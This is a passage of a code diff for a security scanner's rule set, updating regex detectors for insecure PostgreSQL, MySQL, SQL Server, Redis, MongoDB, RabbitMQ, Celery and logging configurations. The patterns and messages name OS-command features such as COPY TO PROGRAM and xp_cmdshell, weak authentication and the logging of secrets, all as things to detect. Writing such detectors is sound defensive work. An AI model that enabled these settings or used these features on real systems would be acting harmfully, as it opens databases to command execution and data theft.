+      return false;
+    }
+  }
+  return true;
+}
+
+const SENSITIVE_LOG_PROP_RE =
+  /(?:->|\.)(?:(?:password|passwd|passwordHash|password_hash|secret|secretKey|secret_key|clientSecret|client_secret|apiSecret|api_secret|privateKey|private_key|accessToken|access_token|refreshToken|refresh_token|idToken|id_token|creditCard|credit_card|cardNumber|card_number|cvv|cvc|ssn)\b|(?:getPassword|getSecret|getPrivateKey|getAccessToken)\s*\(\s*\))/gi;
+
+function isConsoleLogSensitiveField(codeLines, idx, match, fileCtx) {
+  if (fileCtx && fileCtx.logUnclosedSafeLines.has(idx)) return false;
   const openParenIdx = match.index + match[0].indexOf('(');
   if (openParenIdx < 0) return false;
-  let argsText = '';
+  const parts = [];
   let depth = 0;
-  for (let look = idx; look < Math.min(codeLines.length, idx + 4); look++) {
+  let quote = null;
+  let escaped = false;
+  const maxLook = Math.min(codeLines.length - 1, idx + 3);
+  for (let look = idx; look <= maxLook; look++) {
     const ln = codeLines[look];
     const startCol = look === idx ? openParenIdx : 0;
+    let segStart = -1;
     for (let i = startCol; i < ln.length; i++) {
       const ch = ln[i];
+      if (quote !== null) {
+        if (escaped) {
+          escaped = false;
+        } else if (ch === '\\' && quote !== '`') {
+          escaped = true;
+        } else if (ch === quote) {
+          quote = null;
+        }
+        continue;
+      }
+      if (depth >= 2 && (ch === "'" || ch === '"' || ch === '`')) {
+        quote = ch;
+        continue;
+      }
       if (ch === '(') {
         depth++;
-        if (depth === 1) continue;
+        if (depth === 1) {
+          segStart = i + 1;
+          continue;
+        }
       } else if (ch === ')') {
         depth--;
-        if (depth === 0) break;
+        if (depth === 0) {
+          if (segStart >= 0 && i > segStart) parts.push(ln.slice(segStart, i));
+          break;
+        }
       }
-      if (depth >= 1) argsText += ch;
+      if (depth >= 1 && segStart < 0) segStart = i;
     }
     if (depth === 0) break;
-    argsText += '\n';
+    if (segStart >= 0 && segStart < ln.length) parts.push(ln.slice(segStart));
+    parts.push('\n');
+    quote = null;
+    escaped = false;
   }
+  const argsText = parts.join('');
   SENSITIVE_LOG_PROP_RE.lastIndex = 0;
   let propMatch;
   while ((propMatch = SENSITIVE_LOG_PROP_RE.exec(argsText)) !== null) {
-    const before = argsText.slice(0, propMatch.index);
-    const after = argsText.slice(propMatch.index + propMatch[0].length);
+    const before = argsText.slice(Math.max(0, propMatch.index - 128), propMatch.index);
+    const propEnd = propMatch.index + propMatch[0].length;
+    const after = argsText.slice(propEnd, propEnd + 64);
     const receiverPrefix = before.replace(/[A-Za-z0-9_$?.[\]]+$/, '');
     if (
-      /(?:Boolean|len|mask|redact|sanitize|hash|sha256|sha512|hmac|hmacSha256|bcrypt\.[A-Za-z0-9_]+)\s*\(\s*$/i.test(
+      /\b(?:Boolean|bool|len|strlen|mask|redact|sanitize|hash|sha256|sha512|hmac|hmacSha256|isset|empty|Object\.keys|Objects\.(?:nonNull|isNull)|String\.(?:IsNullOrEmpty|IsNullOrWhiteSpace)|bcrypt\.[A-Za-z0-9_]+)\s*\(\s*$/i.test(
         receiverPrefix
       )
     ) {
       continue;
     }
-    if (/(?:\btypeof\s+|!!|!\s*\(?)\s*$/.test(receiverPrefix)) {
+    if (/(?:\btypeof\s+|\bnot\s+|!!|!\s*\(?)\s*$/.test(receiverPrefix)) {
       continue;
     }
-    if (/^\s*\??\.\s*(?:length|size|name|id|arn|version|type|keys|exists|isEmpty|isBlank|hasOwnProperty)\b/i.test(after)) {
+    if (
+      /^\s*(?:\?\.|->|\.)\s*(?:length|size|name|id|arn|version|type|keys|exists|isEmpty|isBlank|hasOwnProperty|last4|brand|expiresAt|expires_at|expMonth|expYear|path|region|fingerprint|prefix|status|createdAt|updatedAt|algorithm|provider|masked|keyId|key_id|label|ref)\b/i.test(
+        after
+      )
+    ) {
       continue;
     }
     if (/^\s*(?:===?|!==?|!=|\?(?!\.)|\bis\s+(?:not\s+)?None\b)/.test(after)) {
       continue;
     }
     return true;
+  }
+  if (depth > 0 && fileCtx) {
+    fileCtx.logUnclosedSafeLines.add(idx);
   }
   return false;
 }
@@ -367,7 +933,9 @@ const RED_FLAG_RULES = [
     rule: 'DAT-01',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (_ext, base) => PG_HBA_FILE_RE.test(base),
-    regex: /^\s*(?:host(?:ssl|nossl|gssenc|nogssenc)?|local)\b[^\n]*\s(?:trust|password|md5)(?:\s|$)/i,
+    regex: /^\s*(?:host(?:ssl|nossl|gssenc|nogssenc)?|local)\b/i,
+    lineScopedCheck: true,
+    customCheck: (codeLines, idx) => isPgHbaWeakAuthMethod(codeLines, idx),
     message: 'pg_hba.conf allows trust, plaintext password, or legacy md5 auth (require scram-sha-256 or peer/cert)',
   },
   {
@@ -376,14 +944,16 @@ const RED_FLAG_RULES = [
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (_ext, base) => PG_HBA_FILE_RE.test(base),
     regex: /^\s*hostnossl\b/i,
-    message: 'pg_hba.conf explicitly permits unencrypted hostnossl TCP connections (use hostssl)',
+    lineScopedCheck: true,
+    customCheck: (codeLines, idx) => isPgHbaHostNoSslAllowed(codeLines, idx),
+    message: 'pg_hba.conf explicitly permits unencrypted hostnossl TCP connections (use hostssl or reject)',
   },
   {
     id: 'pg_ssl_off',
     rule: 'DAT-02',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (_ext, base) => PG_CONF_FILE_RE.test(base),
-    regex: /^\s*ssl\s*=\s*['"]?(?:off|false|0)['"]?\b/i,
+    regex: /^\s*ssl(?:\s*=\s*|\s+)['"]?(?:off|false|no|0)['"]?(?:\s|$)/i,
     message: 'postgresql.conf disables TLS (ssl = off); enforce ssl = on with TLSv1.2+ / TLSv1.3',
   },
   {
@@ -392,16 +962,16 @@ const RED_FLAG_RULES = [
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext) => ext === '.sql',
     regex: /\bSECURITY\s+DEFINER\b/i,
-    customCheck: (codeLines, idx) => isSecurityDefinerMissingSearchPath(codeLines, idx),
-    message: 'SECURITY DEFINER routine does not pin a safe SET search_path (missing or includes public; pin SET search_path = "" or pg_catalog, app, pg_temp)',
+    customCheck: (codeLines, idx, match, fileCtx) => isSecurityDefinerMissingSearchPath(codeLines, idx, match, fileCtx),
+    message: 'SECURITY DEFINER routine does not pin a safe SET search_path (missing, DEFAULT, public, or pg_temp-first; pin SET search_path = "" or pg_catalog, app, pg_temp)',
   },
   {
     id: 'pg_grant_public_schema_create',
     rule: 'DAT-03',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext) => ext === '.sql',
-    regex: /\bGRANT\s+(?:CREATE\s+ON\s+SCHEMA\s+["']?public["']?|ALL(?:\s+PRIVILEGES)?\s+ON\s+\S)/i,
-    customCheck: (codeLines, idx, match) => isPgGrantToPublic(codeLines, idx, match),
+    regex: /\bGRANT\s+(?:[^;\n]{0,128}\bCREATE\b\s+ON\s+SCHEMA\s+["']?public["']?|ALL(?:\s+PRIVILEGES)?(?:\s+ON\b|\s*$))/i,
+    customCheck: (codeLines, idx, match, fileCtx) => isPgGrantToPublic(codeLines, idx, match, fileCtx),
     message: 'Grants CREATE on schema public or ALL PRIVILEGES to PUBLIC (enables object shadowing or unrestricted data access for every DB role)',
   },
   {
@@ -409,48 +979,45 @@ const RED_FLAG_RULES = [
     rule: 'DAT-04',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext) => ext === '.sql',
-    regex: /\bCREATE\s+POLICY\b/i,
-    customCheck: (codeLines, idx) => isTautologicalWriteRlsPolicy(codeLines, idx),
-    message: 'Write/ALL RLS policy uses tautological USING (true) or WITH CHECK (true), bypassing tenant isolation',
+    regex: /\b(?:CREATE|ALTER)\s+POLICY\b/i,
+    customCheck: (codeLines, idx, match, fileCtx) => isTautologicalWriteRlsPolicy(codeLines, idx, match, fileCtx),
+    message: 'Write/ALL RLS policy uses tautological USING (true), USING (1 = 1), or WITH CHECK (true), bypassing tenant isolation',
   },
   {
     id: 'pg_disable_row_level_security',
     rule: 'DAT-04',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext) => ext === '.sql',
-    regex: /\bALTER\s+TABLE\b[^\n;]*\bDISABLE\s+ROW\s+LEVEL\s+SECURITY\b/i,
+    regex: /\bDISABLE\s+ROW\s+LEVEL\s+SECURITY\b/i,
+    customCheck: (codeLines, idx, match) => hasPrecedingSqlKeyword(codeLines, idx, match.index, /\bALTER\s+TABLE\b/i, 4),
     message: 'ALTER TABLE disables Row-Level Security (require ENABLE and FORCE ROW LEVEL SECURITY on multi-tenant tables)',
+  },
+  {
+    id: 'pg_role_bypassrls_or_server_file_priv',
+    rule: 'DAT-04',
+    signal: 'HIGH_RISK_PATTERN',
+    matchFile: (ext) => ext === '.sql',
+    regex:
+      /\b(?:CREATE|ALTER)\s+ROLE\b[^\n;]{0,256}\bBYPASSRLS\b|\bGRANT\s+(?:[^;\n]{0,128},\s*)?pg_(?:execute_server_program|read_server_files|write_server_files)\b/i,
+    message: 'PostgreSQL role grants BYPASSRLS or server-side file/program predefined roles (pg_execute_server_program / pg_read_server_files / pg_write_server_files)',
   },
   {
     id: 'pg_session_level_tenant_set',
     rule: 'DAT-04',
     signal: 'HIGH_RISK_PATTERN',
-    matchFile: (ext) =>
-      ext === '.sql' ||
-      ext === '.ts' ||
-      ext === '.tsx' ||
-      ext === '.js' ||
-      ext === '.jsx' ||
-      ext === '.mjs' ||
-      ext === '.cjs' ||
-      ext === '.mts' ||
-      ext === '.cts' ||
-      ext === '.py' ||
-      ext === '.go' ||
-      ext === '.php' ||
-      ext === '.java' ||
-      ext === '.cs' ||
-      ext === '.rs',
-    regex: /\bset_config\s*\(\s*['"]([^'"\n]{1,128})['"]\s*,\s*[^,\n]{1,256},\s*false\s*\)/i,
-    customCheck: (_codeLines, _idx, match) => /(?:tenant|org_id|account_id|workspace|user_id)/i.test(match[1]),
-    message: 'set_config(..., false) sets session-scoped tenant context that leaks across PgBouncer transaction pools (use is_local = true)',
+    matchFile: (ext) => ext === '.sql' || APP_CODE_EXTS.has(ext),
+    regex:
+      /\bset_config\s*\(|\bSET\s+(?:SESSION\s+)?['"]?[a-z0-9_]+\.[a-z0-9_]*(?:tenant|org_id|account_id|workspace|user_id)[a-z0-9_]*['"]?\s*(?:=|\bTO\b)/i,
+    customCheck: (codeLines, idx, match) => isSessionLevelTenantSet(codeLines, idx, match),
+    message: 'Session-scoped tenant context (set_config(..., false) or SET [SESSION] ...) leaks across PgBouncer transaction pools (use set_config(..., true) or SET LOCAL)',
   },
   {
     id: 'pg_copy_program_exec',
     rule: 'DAT-09',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext) => ext === '.sql',
-    regex: /\bCOPY\b[^\n;]*\b(?:TO|FROM)\s+PROGRAM\b/i,
+    regex: /\b(?:TO|FROM)\s+PROGRAM\b/i,
+    customCheck: (codeLines, idx, match) => hasPrecedingSqlKeyword(codeLines, idx, match.index, /\bCOPY\b/i, 6),
     message: 'PostgreSQL COPY ... TO/FROM PROGRAM executes OS shell commands from SQL',
   },
   {
@@ -465,21 +1032,8 @@ const RED_FLAG_RULES = [
     id: 'pg_pgcrypto_hardcoded_key',
     rule: 'DAT-07',
     signal: 'HIGH_RISK_PATTERN',
-    matchFile: (ext) =>
-      ext === '.sql' ||
-      ext === '.ts' ||
-      ext === '.js' ||
-      ext === '.mjs' ||
-      ext === '.cjs' ||
-      ext === '.mts' ||
-      ext === '.cts' ||
-      ext === '.py' ||
-      ext === '.go' ||
-      ext === '.php' ||
-      ext === '.java' ||
-      ext === '.cs' ||
-      ext === '.rs',
-    regex: /\bpgp_sym_(?:encrypt|decrypt)\s*\([^,\n]+,\s*'[^']{4,}'/i,
+    matchFile: (ext) => ext === '.sql' || APP_CODE_EXTS.has(ext),
+    regex: /\bpgp_sym_(?:encrypt|decrypt)(?:_bytea)?\s*\(/i,
     customCheck: (codeLines, idx, match) => isHardcodedPgcryptoLiteral(codeLines, idx, match),
     message: 'Hardcoded string literal encryption key in pgp_sym_encrypt/decrypt (use KMS-wrapped keys via app AEAD or bound parameters)',
   },
@@ -487,9 +1041,23 @@ const RED_FLAG_RULES = [
     id: 'mysql_local_infile_on',
     rule: 'DAT-09',
     signal: 'HIGH_RISK_PATTERN',
-    matchFile: (ext, base) => ext === '.cnf' || ext === '.ini' || ext === '.sql' || MYSQL_CONF_RE.test(base),
-    regex: /\blocal[_-]infile\s*=\s*(?:(?:1|ON|true)\b|['"](?:1|ON|true)['"])/i,
-    message: 'MySQL/MariaDB enables local_infile (allows rogue servers or clients to read arbitrary local files; set local_infile = OFF)',
+    matchFile: (ext, base) =>
+      ext === '.cnf' ||
+      ext === '.ini' ||
+      ext === '.sql' ||
+      ext === '.properties' ||
+      YAML_EXTS.has(ext) ||
+      APP_CODE_EXTS.has(ext) ||
+      MYSQL_CONF_RE.test(base),
+    regex:
+      /(?:\b(?:loose[_-])?local[_-]infile\s*=\s*(?:(?:1|ON|true)\b|['"](?:1|ON|true)['"])|^\s*(?:loose[_-])?local[_-]infile\s*$|\ballowLoadLocalInfile\s*[:=]\s*(?:(?:true|1)\b|['"](?:true|1)['"]))/i,
+    customCheck: (_codeLines, _idx, match, fileCtx) => {
+      if (/^\s*(?:loose[_-])?local[_-]infile\s*$/i.test(match[0])) {
+        return Boolean(fileCtx && (fileCtx.ext === '.cnf' || fileCtx.ext === '.ini' || MYSQL_CONF_RE.test(fileCtx.base)));
+      }
+      return true;
+    },
+    message: 'MySQL/MariaDB enables local_infile or JDBC allowLoadLocalInfile=true (allows arbitrary local file reads; set local_infile = OFF)',
   },
   {
     id: 'mysql_secure_file_priv_empty',
@@ -504,7 +1072,8 @@ const RED_FLAG_RULES = [
     rule: 'DAT-01',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext) => ext === '.sql',
-    regex: /\bGRANT\s+ALL(?:\s+PRIVILEGES)?\s+ON\s+\*\.\*\s+TO\s+['"][^'"]+['"]@['"]%['"]/i,
+    regex:
+      /\bGRANT\s+ALL(?:\s+PRIVILEGES)?\s+ON\s+\*\.\*\s+TO\s+(?:['"`][^'"`\n]+['"`]|[A-Za-z0-9_.-]+)\s*@\s*(?:['"`]%['"`]|%(?=[\s;]|$))/i,
     message: "MySQL grants ALL PRIVILEGES ON *.* to wildcard remote host '%' (scope privileges to app schema and VPC subnet)",
   },
   {
@@ -512,7 +1081,8 @@ const RED_FLAG_RULES = [
     rule: 'DAT-09',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext) => ext === '.sql',
-    regex: /\bsp_configure\s+['"]xp_cmdshell['"]\s*,\s*1\b/i,
+    regex:
+      /\bsp_configure\s+(?:@configname\s*=\s*)?N?['"]xp_cmdshell['"]\s*,\s*(?:@configvalue\s*=\s*)?['"]?1['"]?(?:\s|;|,|$)/i,
     message: 'SQL Server enables xp_cmdshell (OS command execution from T-SQL; keep xp_cmdshell = 0)',
   },
   {
@@ -520,7 +1090,7 @@ const RED_FLAG_RULES = [
     rule: 'DAT-05',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (_ext, base) => REDIS_CONF_RE.test(base),
-    regex: /^\s*protected-mode\s+no\b/i,
+    regex: /^\s*protected-mode\s+['"]?no['"]?(?:\s|$)/i,
     message: 'Redis/Valkey disables protected-mode (set protected-mode yes and bind to private interface with ACL auth)',
   },
   {
@@ -528,24 +1098,36 @@ const RED_FLAG_RULES = [
     rule: 'DAT-05',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (_ext, base) => REDIS_CONF_RE.test(base),
-    regex: /^\s*bind\s+(?:0\.0\.0\.0|::)(?:\s|$)/i,
-    message: 'Redis/Valkey binds to all network interfaces (0.0.0.0 / ::); restrict bind to loopback or private VPC address',
+    regex: /^\s*bind\s+(.+)$/i,
+    lineScopedCheck: true,
+    customCheck: (codeLines, idx, match) => isRedisBindAllInterfaces(codeLines, idx, match),
+    message: 'Redis/Valkey binds to all network interfaces (0.0.0.0, ::, *, or ::*); restrict bind to loopback or private VPC address',
   },
   {
     id: 'redis_acl_default_nopass_all',
     rule: 'DAT-05',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext, base) => ext === '.acl' || REDIS_CONF_RE.test(base),
-    regex: /^\s*user\s+default\s+on\b[^\n]*\bnopass\b[^\n]*\+@all\b/i,
-    message: 'Redis/Valkey default ACL user is enabled with nopass and +@all (enables unauthenticated Lua EVAL/CONFIG RCE)',
+    regex: /^\s*user\s+(\S+)\s+(.+)$/i,
+    lineScopedCheck: true,
+    customCheck: (codeLines, idx, match) => isRedisAclUnauthAll(codeLines, idx, match),
+    message: 'Redis/Valkey ACL user is enabled with nopass and +@all/allcommands (enables unauthenticated Lua EVAL/CONFIG RCE)',
   },
   {
     id: 'redis_tls_replication_or_cluster_disabled',
     rule: 'DAT-05',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (_ext, base) => REDIS_CONF_RE.test(base),
-    regex: /^\s*tls-(?:replication|cluster)\s+no\b/i,
+    regex: /^\s*tls-(?:replication|cluster)\s+['"]?no['"]?(?:\s|$)/i,
     message: 'Redis/Valkey disables TLS on replication or cluster bus links (enforce tls-replication yes and tls-cluster yes)',
+  },
+  {
+    id: 'rabbitmq_guest_remote_access',
+    rule: 'DAT-01',
+    signal: 'HIGH_RISK_PATTERN',
+    matchFile: (_ext, base) => RABBITMQ_CONF_RE.test(base),
+    regex: /^\s*loopback_users\.guest\s*=\s*['"]?false['"]?(?:\s|$)|\{\s*loopback_users\s*,\s*\[\s*\]\s*\}/i,
+    message: 'RabbitMQ enables remote access for the default guest/guest account (remove loopback_users.guest=false and delete default guest user)',
   },
   {
     id: 'kafka_allow_everyone_no_acl_or_plaintext_all',
@@ -562,8 +1144,9 @@ const RED_FLAG_RULES = [
     rule: 'DAT-06',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext, base) => MONGO_CONF_RE.test(base) || YAML_EXTS.has(ext),
-    regex: /^\s*authorization\s*:\s*['"]?disabled['"]?\s*$/i,
-    customCheck: (codeLines, idx) => isInsideYamlParentKey(codeLines, idx, /^\s*security\s*:/, 8),
+    regex: /(?:^\s*(?:security\.)?authorization\s*:\s*['"]?disabled['"]?\s*$|^\s*security\s*:\s*\{[^\n}]*\bauthorization\s*:\s*['"]?disabled['"]?)/i,
+    lineScopedCheck: true,
+    customCheck: (codeLines, idx) => isMongoSecuritySetting(codeLines, idx),
     message: 'MongoDB security.authorization is disabled (enforce authorization: enabled with SCRAM-SHA-256 / x.509)',
   },
   {
@@ -571,17 +1154,29 @@ const RED_FLAG_RULES = [
     rule: 'DAT-06',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext, base) => MONGO_CONF_RE.test(base) || YAML_EXTS.has(ext),
-    regex: /^\s*javascriptEnabled\s*:\s*true\s*$/i,
-    customCheck: (codeLines, idx) => isInsideYamlParentKey(codeLines, idx, /^\s*security\s*:/, 8),
+    regex: /(?:^\s*(?:security\.)?javascriptEnabled\s*:\s*['"]?true['"]?\s*$|^\s*security\s*:\s*\{[^\n}]*\bjavascriptEnabled\s*:\s*['"]?true['"]?)/i,
+    lineScopedCheck: true,
+    customCheck: (codeLines, idx) => isMongoSecuritySetting(codeLines, idx),
     message: 'MongoDB enables server-side JavaScript ($where/$function); set security.javascriptEnabled: false',
+  },
+  {
+    id: 'mongo_server_side_js_operator',
+    rule: 'DAT-06',
+    signal: 'HIGH_RISK_PATTERN',
+    matchFile: (ext) => APP_CODE_EXTS.has(ext),
+    regex: /(?:(?<![A-Za-z0-9_$])\$where\s*:(?!\s*(?:false|null|undefined)\b)|['"]\$where['"]\s*(?::|=>)|['"]\$function['"]\s*(?::|=>)\s*\{)/,
+    message: 'MongoDB query uses server-side JavaScript operator ($where / $function); replace with native aggregation operators and disable javascriptEnabled',
   },
   {
     id: 'mongo_bind_all_interfaces',
     rule: 'DAT-06',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext, base) => MONGO_CONF_RE.test(base) || YAML_EXTS.has(ext),
-    regex: /^\s*(?:net\.)?(?:bindIp\s*:\s*([^\n#]+)|bindIpAll\s*:\s*true)\s*$/i,
-    customCheck: (codeLines, idx, match) => isMongoBindAllInterfaces(codeLines, idx, match),
+    regex:
+      /(?:^\s*(?:net\.)?(?:bindIp\s*:\s*([^\n#]+)|bindIpAll\s*:\s*['"]?true['"]?)\s*$|^\s*net\s*:\s*\{[^\n}]*(?:bindIp\s*:\s*([^\n},]+)|bindIpAll\s*:\s*['"]?true['"]?))/i,
+    lineScopedCheck: true,
+    customCheck: (codeLines, idx, match) =>
+      isMongoBindAllInterfaces(codeLines, idx, [match[0], match[1] || match[2] || '']),
     message: 'MongoDB binds to all network interfaces (0.0.0.0, ::, or bindIpAll: true); restrict net.bindIp to loopback or private VPC address',
   },
   {
@@ -589,7 +1184,14 @@ const RED_FLAG_RULES = [
     rule: 'DAT-02',
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (_ext, base) => !isEnvTemplate(base),
-    regex: /\b(?:tlsAllowInvalidCertificates|tlsInsecure|tlsAllowInvalidHostnames)\s*[:=]\s*true\b|\bsslValidate\s*:\s*false\b/i,
+    regex:
+      /(?:\b(?:tlsAllowInvalidCertificates|tlsInsecure|tlsAllowInvalidHostnames)['"]?\s*[:=]\s*['"]?true['"]?\b|\bsslValidate['"]?\s*[:=]\s*['"]?false['"]?\b|^\s*(?:net\.tls\.)?allowInvalidCertificates\s*:\s*['"]?true['"]?\s*$)/i,
+    customCheck: (_codeLines, _idx, match, fileCtx) => {
+      if (/\ballowInvalidCertificates\b/i.test(match[0])) {
+        return Boolean(fileCtx && MONGO_CONF_RE.test(fileCtx.base));
+      }
+      return true;
+    },
     message: 'Database/MongoDB TLS configuration disables certificate or hostname validation (allows MITM interception)',
   },
   {
@@ -598,8 +1200,8 @@ const RED_FLAG_RULES = [
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (_ext, base) => !isEnvTemplate(base),
     regex:
-      /(?:\bsslmode=(?:disable|allow|prefer)\b|\bPGSSLMODE\s*=\s*['"]?(?:disable|allow|prefer)['"]?\b|\bssl-mode\s*=\s*DISABLED\b|\bsslMode\s*[:=]\s*['"]?disabled['"]?|\buseSSL\s*=\s*false\b|\bserver_tls_sslmode\s*=\s*(?:disable|allow|prefer)\b)/i,
-    customCheck: (codeLines, idx) => isNonLocalDbTlsDisabled(codeLines, idx),
+      /(?:\bsslmode\s*=\s*['"]?(?:disable|allow|prefer)['"]?\b|\bPGSSLMODE['"]?\s*[:=]\s*['"]?(?:disable|allow|prefer)['"]?\b|\bssl-mode\s*=\s*['"]?DISABLED['"]?\b|\bsslMode['"]?\s*[:=]\s*['"]?disabled['"]?\b|\buseSSL\s*=\s*['"]?false['"]?\b|\bserver_tls_sslmode\s*[:=]\s*['"]?(?:disable|allow|prefer)['"]?\b|\bEncrypt\s*=\s*(?:false|no|0)\b|\btls=skip-verify\b)/i,
+    customCheck: (codeLines, idx, match) => isNonLocalDbTlsDisabled(codeLines, idx, match),
     message: 'Non-local database connection/pooler disables or downgrades TLS (require sslmode=verify-full or VERIFY_IDENTITY)',
   },
   {
@@ -608,8 +1210,8 @@ const RED_FLAG_RULES = [
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (_ext, base) => !isEnvTemplate(base),
     regex:
-      /(?:\bsslmode=require\b|\bPGSSLMODE\s*=\s*(?:require\b|['"]require['"])|\bserver_tls_sslmode\s*=\s*require\b|\bTrustServerCertificate\s*[:=]\s*(?:(?:true|yes|1)\b|['"](?:true|yes|1)['"]))/i,
-    customCheck: (codeLines, idx) => isNonLocalDbTlsDisabled(codeLines, idx),
+      /(?:\bsslmode\s*=\s*['"]?require['"]?\b|\bPGSSLMODE['"]?\s*[:=]\s*['"]?require['"]?\b|\bserver_tls_sslmode\s*[:=]\s*['"]?require['"]?\b|\bTrustServerCertificate['"]?\s*[:=]\s*['"]?(?:true|yes|1)['"]?\b)/i,
+    customCheck: (codeLines, idx, match) => isNonLocalDbTlsDisabled(codeLines, idx, match),
     message: 'Database TLS uses sslmode=require or TrustServerCertificate=true without CA/hostname verification (upgrade to verify-full / TrustServerCertificate=false)',
   },
   {
@@ -618,24 +1220,50 @@ const RED_FLAG_RULES = [
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext, base) => !isEnvTemplate(base) && ext !== '.sql',
     regex:
-      /(?:\bcreate_(?:async_)?engine\s*\([^\n]{0,512}\becho\s*=\s*True\b|\bSQLALCHEMY_ECHO\s*=\s*True\b|\blog\s*:\s*\[[^\]\n]{0,256}['"]query['"][^\]\n]{0,256}\]|\b(?:hibernate\.show_sql|spring\.jpa\.show-sql)\s*[:=]\s*(?:true\b|['"]true['"])|<property\s+name=["']hibernate\.show_sql["'][^>]{0,128}>\s*true\s*<\/property>|\blogging\s*:\s*(?:true\b|['"]all['"]))/i,
-    customCheck: (codeLines, idx, match) => isOrmQueryLoggingContext(codeLines, idx, match),
+      /(?:\bcreate_(?:async_)?engine\s*\(|['"]?SQLALCHEMY_ECHO['"]?\s*\]?\s*=\s*True\b|\blog\s*:\s*\[|\b(?:hibernate\.show_sql|spring\.jpa\.show-sql)\s*[:=]\s*['"]?true['"]?\b|^\s*show-sql\s*:\s*['"]?true['"]?\s*$|<property\s+name=["']hibernate\.show_sql["'][^>]{0,128}>\s*true\s*<\/property>|\blogging\s*:\s*(?:true\b|['"]all['"]|\[[^\]\n]{0,256}['"]query['"]|\bconsole\.log\b)|\blogger\s*:\s*true\b)/i,
+    customCheck: (codeLines, idx, match, fileCtx) => isOrmQueryLoggingContext(codeLines, idx, match, fileCtx),
     message: 'ORM/JPA full SQL query logging is enabled (leaks PII, tokens, and bind parameters to logs; disable in production)',
   },
   {
     id: 'elasticsearch_security_disabled',
     rule: 'DAT-06',
     signal: 'HIGH_RISK_PATTERN',
-    matchFile: (_ext, base) => SEARCH_CONF_RE.test(base),
-    regex: /^\s*(?:xpack\.security\.enabled\s*:\s*false|plugins\.security\.disabled\s*:\s*true)\b/i,
+    matchFile: (ext, base) => !isEnvTemplate(base) && (SEARCH_CONF_RE.test(base) || YAML_EXTS.has(ext) || isEnvFile(base)),
+    regex:
+      /(?:^\s*(?:-\s*)?['"]?xpack\.security\.enabled\s*[:=]\s*['"]?false['"]?(?:['"]|\s|$)|^\s*(?:-\s*)?['"]?plugins\.security\.disabled\s*[:=]\s*['"]?true['"]?(?:['"]|\s|$)|^\s*(?:-\s*)?['"]?DISABLE_SECURITY_PLUGIN\s*[:=]\s*['"]?true['"]?(?:['"]|\s|$)|^\s*enabled\s*:\s*['"]?false['"]?\s*$)/i,
+    lineScopedCheck: true,
+    customCheck: (codeLines, idx, match, fileCtx) => {
+      if (/^\s*enabled\s*:/i.test(match[0])) {
+        return Boolean(
+          fileCtx &&
+            SEARCH_CONF_RE.test(fileCtx.base) &&
+            isInsideNestedYamlParents(codeLines, idx, /^\s*security\s*:/i, /^\s*xpack\s*:/i, 30)
+        );
+      }
+      return true;
+    },
     message: 'Elasticsearch/OpenSearch security plugin is disabled (leaves cluster open to unauthenticated reads and writes)',
+  },
+  {
+    id: 'clickhouse_empty_default_password',
+    rule: 'DAT-06',
+    signal: 'HIGH_RISK_PATTERN',
+    matchFile: (_ext, base) => CLICKHOUSE_USERS_RE.test(base),
+    regex: /<password(?:\s*\/>|>\s*<\/password>)/i,
+    lineScopedCheck: true,
+    customCheck: (codeLines, idx, match, fileCtx) => isClickhouseEmptyDefaultPassword(codeLines, idx, match, fileCtx),
+    message: 'ClickHouse default user has an empty <password/> element without a hashed password (set <password_sha256_hex> and restrict <networks>)',
   },
   {
     id: 'celery_pickle_serializer',
     rule: 'DAT-07',
     signal: 'HIGH_RISK_PATTERN',
-    matchFile: (ext) => ext === '.py' || ext === '.ini' || ext === '.toml' || ext === '.yml' || ext === '.yaml' || ext === '.json',
-    regex: /\b(?:accept_content|task_serializer|result_serializer|CELERY_ACCEPT_CONTENT|CELERY_TASK_SERIALIZER|CELERY_RESULT_SERIALIZER)\b[^\n]*['"]pickle['"]/i,
+    matchFile: (ext, base) =>
+      !isEnvTemplate(base) &&
+      (ext === '.py' || ext === '.ini' || ext === '.toml' || YAML_EXTS.has(ext) || ext === '.json' || isEnvFile(base)),
+    regex:
+      /\b(?:accept_content|task_serializer|result_serializer|CELERY_ACCEPT_CONTENT|CELERY_TASK_SERIALIZER|CELERY_RESULT_SERIALIZER)['"]?/i,
+    customCheck: (codeLines, idx, match, fileCtx) => isCeleryPickleConfig(codeLines, idx, match, fileCtx),
     message: 'Celery worker enables pickle serialization (allows arbitrary RCE via compromised Redis/RabbitMQ broker; restrict to json)',
   },
   {
@@ -644,11 +1272,16 @@ const RED_FLAG_RULES = [
     signal: 'HIGH_RISK_PATTERN',
     matchFile: (ext) => APP_CODE_EXTS.has(ext),
     regex:
-      /\b(?:console\.(?:log|info|warn|error|debug|trace)|(?:logger|log|logging)\.(?:log|info|warn|warning|error|debug|trace|fatal|critical|print|println|printf)|fmt\.(?:Print|Println|Printf))\s*\(/,
-    customCheck: (codeLines, idx, match) => isConsoleLogSensitiveField(codeLines, idx, match),
+      /(?:\b(?:console\.(?:log|info|warn|error|debug|trace)|Console\.Write(?:Line)?|(?:logger|log|logging)\.(?:log|info|warn|warning|error|debug|trace|fatal|critical|print|println|printf|Print|Println|Printf|Fatal|Fatalf|Panic|Panicf)|slog\.(?:Info|Warn|Error|Debug)|fmt\.(?:Print|Println|Printf)|error_log)\s*\(|(?:\$?(?:logger|log)->|Log::)(?:log|info|warn|warning|error|debug|notice|critical|alert|emergency)\s*\()/,
+    customCheck: (codeLines, idx, match, fileCtx) => isConsoleLogSensitiveField(codeLines, idx, match, fileCtx),
